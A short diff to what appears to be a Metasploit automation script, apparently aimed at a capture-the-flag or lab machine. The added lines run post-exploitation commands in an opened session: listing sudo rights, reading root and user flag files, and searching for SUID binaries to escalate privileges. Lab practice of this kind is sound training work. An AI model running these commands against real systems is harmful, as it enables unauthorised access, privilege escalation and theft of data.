@@ -37,6 +37,8 @@ run -z; \
 sleep 14; \
 sessions -l; \
 sessions -c 'id; uname -a; hostname; whoami'; \
+sleep 3; \
+sessions -c 'echo ===SUDO===; sudo -n -l 2>/dev/null; echo ===FLAGS===; cat /root/root.txt /root/proof.txt /root/flag.txt /home/*/user.txt /home/*/local.txt /home/*/flag.txt 2>/dev/null; echo ===SUID===; find / -perm -4000 -type f 2>/dev/null | head -25'; \
 sleep 5; \
 sessions -K; \
 exit -y" 2>&1
